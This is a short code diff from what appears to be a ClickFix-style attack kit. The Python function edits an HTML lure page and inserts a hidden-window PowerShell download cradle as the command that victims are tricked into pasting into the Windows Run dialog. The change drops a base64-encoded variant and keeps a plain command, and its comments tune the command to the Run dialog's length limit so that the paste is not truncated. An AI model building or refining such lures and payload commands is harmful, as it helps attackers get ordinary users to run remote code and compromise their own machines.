@@ -394,16 +394,11 @@ def _apply_cradle_evasion():
     else:
         _remove_stage1_hta()
         cmd = _build_cradle_command(url)
-        if any(_evasion_flags.values()):
-            # Evasion cradles contain $ variables that PowerShell's parent
-            # shell would interpolate when the command is pasted into a
-            # PowerShell window.  -EncodedCommand takes a base64-encoded
-            # UTF-16LE string, sidestepping all quoting and interpolation
-            # issues across PowerShell, cmd.exe, and the Run dialog.
-            encoded = base64.b64encode(cmd.encode('utf-16-le')).decode('ascii')
-            new_line = f'let PAYLOAD_COMMAND = `powershell -w hidden -enc {encoded}`;'
-        else:
-            new_line = f'let PAYLOAD_COMMAND = `powershell -w hidden -c "{cmd}"`;'
+        # The ClickFix attack flow pastes into the Run dialog, which goes
+        # through cmd.exe — no $ interpolation.  Using -c keeps the command
+        # short enough for the Run dialog's character limit; -enc produces
+        # a long base64 blob that the Run dialog silently truncates.
+        new_line = f'let PAYLOAD_COMMAND = `powershell -w hidden -c "{cmd}"`;'
     html = html[:m.start()] + new_line + html[m.end():]
     index.write_text(html)
 
